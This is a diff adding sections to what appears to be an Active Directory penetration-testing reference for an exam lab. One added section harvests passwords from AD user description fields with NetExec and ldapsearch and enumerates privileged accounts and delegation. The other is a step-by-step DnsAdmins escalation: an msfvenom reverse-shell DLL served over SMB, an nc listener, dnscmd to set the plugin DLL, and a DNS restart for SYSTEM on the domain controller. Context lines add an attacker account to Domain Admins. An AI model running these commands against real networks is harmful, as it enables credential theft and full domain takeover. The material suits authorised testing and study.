@@ -217,6 +217,41 @@ ldapsearch -x -H ldap://$IP -b "dc=$(echo $DOMAIN | tr '.' ','|sed 's/,/,dc=/g')
 # More structured:
 ldapdomaindump $IP -o loot/ad/ldapdump 2&gt;/dev/null   # No auth attempt
 </code></pre>
+<h3>User descriptions — passwords hiding in plain sight (get-desc-users)</h3>
+<p>Helpdesks and admins still write real passwords into the AD <code>description</code> field ("temp password is …", "svc account, pwd …"). This is a two-minute, read-only check: run it anonymous first, then again with the first credential you get — authenticated bind usually sees far more descriptions than anonymous.</p>
+<pre class="ref-code"><code class="language-bash"># Anonymous / null bind first (free — costs nothing, no lockout risk):
+netexec ldap $IP -u '' -p '' -M get-desc-users
+# Same thing, short binary name:
+nxc ldap $IP -u '' -p '' -M get-desc-users | tee loot/ad/desc-users-anon.txt
+
+# Authenticated — re-run the moment ANY domain credential works:
+nxc ldap $DC_IP -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" -M get-desc-users | tee loot/ad/desc-users.txt
+
+# Sibling attributes sometimes hold the same secret (module names vary by
+# NetExec version — confirm with: nxc ldap -L | grep -iE 'desc|password|info'):
+nxc ldap $DC_IP -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" -M get-info-users
+ldapsearch -x -H ldap://$DC_IP -D "$AUTH_USER@$DOMAIN" -W -b "$BASE_DN" \
+  "(objectClass=user)" sAMAccountName description info userPassword unixUserPassword \
+  | grep -iB2 -A1 -E "pass|pwd|cred|temp"</code></pre>
+<div class="ref-note"><b>Reading the output:</b> each hit is one user plus their description text. Ignore job titles and phone numbers; a password-shaped string next to "pwd / password / temp / initial" is the find. Note WHICH account it belongs to — the password in svc_backup's description is usually svc_backup's own, but sometimes it is a shared helpdesk/reset password that works on many accounts.</div>
+<div class="ref-warn"><b>Found one? Validate, do not spray blind.</b> First test it once against its own account (<code>nxc smb $DC_IP -u &lt;user&gt; -p '&lt;found&gt;' -d "$DOMAIN"</code>). Before trying it on other accounts, check the lockout policy (<code>nxc ldap $DC_IP -u "$AUTH_USER" -p "$AUTH_PASS" --pass-pol</code>, or the policy gate in the AD sanity map) — one found password sprayed carelessly can lock out the domain. Bank it in the credentials ledger with its source ("description field") for the report.</div>
+<h3>First credential works? Four more one-line LDAP answers</h3>
+<pre class="ref-code"><code class="language-bash"># MachineAccountQuota — can a normal user add computer accounts? (RBCD / shadow-cred fuel, see 7.8)
+nxc ldap $DC_IP -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" -M maq
+# Read MAQ = 0 as "that door is shut"; MAQ &gt; 0 (default 10) means add-computer paths are open.
+
+# Accounts allowed an empty password (PASSWD_NOTREQD) — try '' once per account, policy first:
+nxc ldap $DC_IP -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" --password-not-required
+
+# Protected privileged accounts (adminCount=1) — who is worth targeting:
+nxc ldap $DC_IP -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" --admin-count
+
+# Every delegation relationship in one query (unconstrained / constrained / RBCD):
+nxc ldap $DC_IP -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" --find-delegation
+
+# AD-integrated DNS dump — host list without scanning:
+nxc ldap $DC_IP -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" -M get-network -o ALL=true</code></pre>
+<p>Flag/module names drift between NetExec versions: <code>nxc ldap -h</code> and <code>nxc ldap -L</code> on your installed build are the ground truth if one of these errors.</p>
 </details>
 
 <details id="ref-9-2a-ad-username-candidate-generation">
@@ -1048,6 +1083,40 @@ Set-DomainUserPassword -Identity target -AccountPassword $pass
 Add-ADGroupMember -Identity "Domain Admins" -Members attacker
 net group "Domain Admins" attacker /add /domain  # only if the edge plan verifies it; remove after: net group "Domain Admins" attacker /delete /domain
 </code></pre>
+<h3>DnsAdmins — DNS plugin DLL to SYSTEM on the DC</h3>
+<p><b>Trigger:</b> BloodHound / <code>whoami /groups</code> shows your account in <b>DnsAdmins</b> (direct or nested), or you can add yourself to it via an ACL edge. DnsAdmins looks like a narrow DNS role; it is effectively Tier-0: members can set the DNS service's <code>ServerLevelPluginDll</code>, and the DNS service — running as SYSTEM, usually on the DC itself — loads that DLL at startup.</p>
+<pre class="ref-code"><code class="language-bash"># 1) Confirm membership (from a Windows foothold or any domain session):
+whoami /groups | findstr /i DnsAdmins
+#    From Kali: nxc ldap $DC_IP -u "$AUTH_USER" -p "$AUTH_PASS" --groups | grep -i dns
+
+# 2) Build the plugin DLL on Kali (msfvenom payload DLLs work; a DLL exporting
+#    DnsPluginInitialize is cleaner — a plain msfvenom DLL can hang the DNS service):
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f dll -o dns_plugin.dll
+#    msfvenom = one-machine Metasploit rule: generating the DLL is fine anywhere;
+#    a Meterpreter session still counts against the one target.
+
+# 3) Serve it over SMB from Kali (listener up FIRST):
+impacket-smbserver share . -smb2support
+nc -lvnp $LPORT
+
+# 4) Point the DNS service at it — run as the DnsAdmins member (Windows side;
+#    dnscmd.exe ships with RSAT / on the DC). UNC path or a local DC path both work:
+dnscmd.exe $DC_IP /config /serverlevelplugindll \\$LHOST\share\dns_plugin.dll
+#    Success reads: "Registry property serverlevelplugindll successfully reset."
+#    ERROR_ACCESS_DENIED = you are not really in DnsAdmins (check nested groups).
+
+# 5) Restart DNS so it loads the DLL (DnsAdmins cannot always restart it —
+#    if denied, the DLL loads at next service restart / DC reboot; note it and move on):
+sc.exe \\$DC_IP stop dns
+sc.exe \\$DC_IP start dns
+#    Use sc.exe, never bare sc in PowerShell (sc is a Set-Content alias there).
+
+# 6) Verify + clean up IMMEDIATELY after proof — a leftover plugin DLL reloads
+#    every DNS start and can leave the domain without DNS:
+whoami   # expect nt authority\system on the DC
+reg delete "HKLM\SYSTEM\CurrentControlSet\Services\DNS\Parameters" /v ServerLevelPluginDll /f
+sc.exe \\$DC_IP stop dns &amp; sc.exe \\$DC_IP start dns</code></pre>
+<div class="ref-warn"><b>Exam judgement:</b> restarting DNS briefly interrupts name resolution for the whole domain — in the exam that is your own AD set, so it is acceptable, but start the listener first, take the proof, remove the registry value, and restart DNS clean. Screenshot whoami + hostname + IP together for the report, and record the cleanup.</div>
 </details>
 <details id="ref-9-11-lateral-movement-in-ad">
 <summary>7.10 Lateral Movement in AD</summary>
